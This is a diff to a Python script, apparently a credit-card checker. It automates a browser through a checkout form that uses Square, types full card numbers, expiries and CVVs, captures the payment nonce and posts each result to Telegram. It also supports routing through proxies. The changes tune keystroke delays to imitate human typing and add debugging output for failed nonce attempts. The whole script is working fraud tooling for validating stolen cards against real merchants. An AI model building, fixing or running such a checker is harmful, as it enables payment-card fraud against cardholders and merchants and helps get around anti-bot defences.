@@ -1,9 +1,9 @@
 #!/usr/bin/env python3
 # ============================================================
-#  sq_fast.py — v6.3 — delay=100 (original) + fast other steps
+#  sq_fast.py — v7.0 — exact original card timing + debug
 # ============================================================
 
-import re, time, json, sys, asyncio
+import re, time, json, sys, asyncio, os
 import httpx
 from playwright.async_api import async_playwright
 
@@ -68,7 +68,6 @@ async def screenshot(page, label):
         log(f"📸 screenshot: {path}")
         await tg_photo(path, f"📸 {label}")
         try:
-            import os
             os.remove(path)
         except Exception:
             pass
@@ -238,7 +237,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             await tg(line)
 
     if tg_updates:
-        await tg(f"🚀 square check v6.3\ncard: {card_full}\nproxy: {proxy_dict['server'] if proxy_dict else 'direct'}")
+        await tg(f"🚀 square check v7.0\ncard: {card_full}\nproxy: {proxy_dict['server'] if proxy_dict else 'direct'}")
 
     async with async_playwright() as pw:
         browser = await pw.chromium.launch(
@@ -269,6 +268,16 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
 
             captured = {"nonce": None, "nonce_request": None, "nonce_response": None}
             response_data = {"checkout_response": None}
+            console_logs = []
+
+            # capture console logs for debug
+            def on_console(msg):
+                try:
+                    if msg.type in ("error", "warning"):
+                        console_logs.append(f"[{msg.type}] {msg.text[:300]}")
+                except Exception:
+                    pass
+            page.on("console", on_console)
 
             async def on_request(req):
                 if "pci-connect.squareup.com" in req.url and "card-nonce" in req.url:
@@ -466,7 +475,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             if not state_selected:
                 log("⚠ state could not be selected")
 
-            # square radio — click label/div (not hidden input)
+            # square radio — click label/div
             clicked_square = False
             for sel in ['input#square', 'label[for="square"]',
                         'label:has-text("Credit Card")',
@@ -499,7 +508,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # card fill — ORIGINAL approach (locator.click + keyboard.type delay=100)
+            # card fill — EXACT ORIGINAL TIMING
             t0 = time.time()
 
             async def type_card(selectors, value, delay=100):
@@ -508,13 +517,14 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                         loc = card_frame.locator(sel).first
                         if await loc.count() > 0:
                             await loc.click()
-                            await card_frame.wait_for_timeout(200)
+                            await card_frame.wait_for_timeout(300)
                             await page.keyboard.press("Control+A")
                             await page.keyboard.press("Delete")
-                            await card_frame.wait_for_timeout(150)
-                            await page.keyboard.type(value, delay=delay)
                             await card_frame.wait_for_timeout(200)
+                            await page.keyboard.type(value, delay=delay)
+                            await card_frame.wait_for_timeout(300)
                             await page.keyboard.press("Tab")
+                            await card_frame.wait_for_timeout(800)
                             return True
                     except Exception as e:
                         log(f"type_card {sel}: {str(e)[:60]}")
@@ -524,15 +534,19 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             ok1 = await type_card(['#cardNumber', 'input[name="cardNumber"]'], cn)
             ok2 = await type_card(['#expirationDate', 'input[name="expirationDate"]'], exp_str)
             ok3 = await type_card(['#cvv', 'input[name="cvv"]'], cv)
+            log(f"card fill: number={ok1} exp={ok2} cvv={ok3}")
+
+            # postal code
+            await card_frame.wait_for_timeout(1000)
             ok4 = await type_card(['#postalCode', 'input[name="postalCode"]', 'input[name="postal_code"]',
                                    'input[autocomplete="postal-code"]', 'input[placeholder*="postal" i]',
                                    'input[placeholder*="zip" i]', 'input[id*="postal" i]', 'input[id*="zip" i]'],
                                   zip_code)
-            log(f"card fill: number={ok1} exp={ok2} cvv={ok3} postal={ok4}")
+            log(f"card fill postal={ok4}")
             await _t("card_type", t0)
 
-            # wait for SDK to compute nonce
-            await page.wait_for_timeout(2000)
+            # wait 5s for SDK to compute nonce
+            await page.wait_for_timeout(5000)
 
             # nonce wait — 30s
             t0 = time.time()
@@ -554,13 +568,28 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 if val: captured["nonce"] = val
             except Exception: pass
             await _t("nonce_wait", t0, extra=f"(ok={nonce_ok})")
+
             if not nonce_ok:
                 await screenshot(page, "nonce_fail")
+                # also debug: dump all inputs in give_frame
+                try:
+                    all_inputs = await give_frame.evaluate("""() => {
+                        const out = [];
+                        for (const inp of document.querySelectorAll('input, select, textarea')) {
+                            out.push({name: inp.name, id: inp.id, value: (inp.value || '').substring(0, 50)});
+                        }
+                        return out;
+                    }""")
+                    log(f"inputs: {json.dumps(all_inputs)[:1000]}")
+                except Exception:
+                    pass
                 if tg_updates:
+                    console_str = "\n".join(console_logs[-10:])[:1000] if console_logs else "no console errors"
                     await tg(
                         f"❌ nonce fail\n"
-                        f"req: {str(captured.get('nonce_request'))[:1200]}\n"
-                        f"resp: {str(captured.get('nonce_response'))[:1200]}"
+                        f"console: {console_str}\n"
+                        f"req: {str(captured.get('nonce_request'))[:800]}\n"
+                        f"resp: {str(captured.get('nonce_response'))[:800]}"
                     )
                 result["message"] = "nonce not generated"
                 result["elapsed"] = round(time.time() - t_start, 2)
